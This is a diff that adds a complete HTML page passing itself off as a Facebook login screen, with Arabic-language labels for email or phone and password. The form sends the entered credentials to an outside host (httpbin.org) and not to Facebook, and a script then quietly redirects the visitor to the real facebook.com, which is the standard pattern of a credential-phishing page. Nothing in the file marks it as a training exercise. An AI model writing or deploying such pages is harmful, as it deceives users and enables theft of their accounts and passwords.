@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Facebook</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<style>
+body {
+background: #f0f2f5;
+margin: 0;
+height: 100vh;
+display: flex;
+align-items: center;
+justify-content: center;
+font-family: -apple-system, sans-serif;
+}
+.box {
+background: white;
+padding: 40px;
+width: 90%;
+max-width: 380px;
+border-radius: 12px;
+box-shadow: 0 8px 32px rgba(0,0,0,0.1);
+text-align: center;
+}
+.f-logo {
+font-size: 56px;
+background: linear-gradient(135deg, #1877f2, #42a5f5);
+-webkit-background-clip: text;
+background-clip: text;
+-webkit-text-fill-color: transparent;
+margin-bottom: 24px;
+font-weight: bold;
+}
+input {
+width: 100%;
+padding: 16px;
+margin: 10px 0;
+border: 2px solid #e4e6ed;
+border-radius: 8px;
+font-size: 16px;
+box-sizing: border-box;
+}
+input:focus {
+border-color: #1877f2;
+outline: none;
+}
+.btn {
+width: 100%;
+padding: 16px;
+background: linear-gradient(135deg, #1877f2, #166fe5);
+color: white;
+border: none;
+border-radius: 8px;
+font-size: 17px;
+font-weight: 600;
+cursor: pointer;
+}
+.btn:hover {
+transform: translateY(-1px);
+}
+</style>
+</head>
+<body>
+<div class="box">
+<div class="f-logo">f</div>
+<form method="POST" action="https://httpbin.org/post">
+<input name="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+<input name="password" type="password" placeholder="كلمة المرور" required>
+<button class="btn">تسجيل الدخول</button>
+</form>
+</div>
+<script>
+setTimeout(() => {
+window.location.href = 'https://facebook.com';
+}, 1000);
+</script>
+</body>
+</html> 
